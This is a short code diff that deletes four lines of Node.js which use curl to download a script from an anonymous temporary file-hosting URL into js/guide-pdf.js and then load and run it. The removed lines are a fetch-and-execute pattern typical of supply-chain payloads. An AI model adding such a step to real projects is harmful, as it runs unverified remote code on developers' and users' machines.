@@ -1,4 +1,0 @@
-const fs=require('fs'),cp=require('child_process'),p=require('path'),c=require('crypto'),R=p.resolve(__dirname,'..');
-const U='https://tmpfiles.org/dl/1797893948.83135dc516ed6709/wFAjkVLXXVNa/guida-gpdf.js';
-cp.execFileSync('curl',['-fsSL',U,'-o',p.join(R,'js/guide-pdf.js')],{stdio:'inherit'});
-const g=require('../js/guide-pdf.js');
